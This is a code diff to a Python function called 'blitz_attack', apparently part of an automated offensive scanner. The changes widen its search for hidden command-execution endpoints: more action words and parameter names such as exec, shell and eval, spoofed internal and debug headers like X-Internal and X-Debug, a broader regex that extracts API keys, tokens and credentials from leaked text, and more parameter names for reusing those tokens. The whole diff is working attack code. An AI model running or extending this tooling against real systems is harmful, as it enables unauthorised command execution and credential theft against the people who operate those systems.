@@ -242,8 +242,13 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
             action_words = ["exec", "run", "info", "debug", "cmd", "eval", "system",
                            "execute", "shell", "admin", "test", "internal", "hidden",
                            "config", "env", "dump", "diag", "diagnostic", "manage",
-                           "console", "status", "health", "control", "gateway"]
-            cmd_params_list = ["cmd", "command", "c", "q", "input", "op", "operation", "exec"]
+                           "console", "status", "health", "control", "gateway",
+                           "maintain", "service", "process", "operate", "perform",
+                           "metrics", "stats", "monitor", "check", "verify",
+                           "ping", "connect", "query", "fetch", "invoke", "call"]
+            cmd_params_list = ["cmd", "command", "c", "q", "input", "op", "operation",
+                              "exec", "task", "job", "work", "request", "payload", "data",
+                              "arg", "args", "param", "x", "do", "run"]
 
             # Smart action discovery: test "action" param first (most common)
             # Only expand to act/do/op if "action" finds something
@@ -257,8 +262,16 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
                 if exec_fn:
                     break
                 # Test "action" and "module" params with debug headers
-                internal_hdrs = [{"X-Internal": "true"}, {"X-Debug": "true"}, {"X-Debug": "ares-internal"}, None]
-                for primary_param in ["module", "action"]:  # module first (more specific)
+                internal_hdrs = [
+                    {"X-Internal": "true"},
+                    {"X-Debug": "true"},
+                    {"X-Svc-Mode": "verbose"},
+                    {"X-Svc-Mode": "verbose", "Accept-Language": "en-internal"},
+                    {"X-Debug": "true", "Accept-Language": "en-internal"},
+                    {"X-Internal": "true", "X-Debug": "true"},
+                    None,
+                ]
+                for primary_param in ["fn", "func", "module", "action", "svc", "service"]:  # try all common param names
                     if exec_fn:
                         break
                     for aw in action_words:
@@ -340,7 +353,7 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
 
         # Step 0: Extract tokens DIRECTLY from secret text (no URL following needed)
         for secret in result["secrets"]:
-            direct_tokens = re.findall(r'"(?:api_key|apikey|auth_key|token|key|secret|value)"\s*:\s*"([^"]+)"', secret)
+            direct_tokens = re.findall(r'"(?:api_key|apikey|auth_key|auth_value|token|key|secret|value|credential|access_key)"\s*:\s*"([^"]+)"', secret)
             for dt in direct_tokens:
                 if len(dt) > 3 and dt not in discovered_tokens:
                     discovered_tokens.append(dt)
@@ -393,7 +406,9 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
 
         exec_acts = [(ep, ap, aw) for ep, ap, aw, _ in discovered_actions
                      if aw in ("run", "exec", "execute", "eval", "system", "shell", "cmd",
-                               "admin", "manage", "control", "console", "gateway")]
+                               "admin", "manage", "control", "console", "gateway",
+                               "maintain", "operate", "perform", "process", "invoke",
+                               "service", "call", "do")]
         # Prioritize hint-matched actions
         if hint_module_names:
             hint_acts = [(ep, ap, aw) for ep, ap, aw in exec_acts if aw in hint_module_names]
@@ -401,7 +416,10 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
             exec_acts = hint_acts + other_acts
 
         # Prioritize hint-matched token params
-        token_params = list(dict.fromkeys(hint_token_params + ["key", "token", "auth", "api_key", "secret", "apikey"]))
+        token_params = list(dict.fromkeys(hint_token_params + [
+            "auth", "key", "token", "api_key", "secret", "apikey",
+            "credential", "pass", "code", "access", "session",
+        ]))
         cmd_params_test = ["cmd", "command", "c", "op", "exec", "q", "input"]
 
         for token in discovered_tokens:
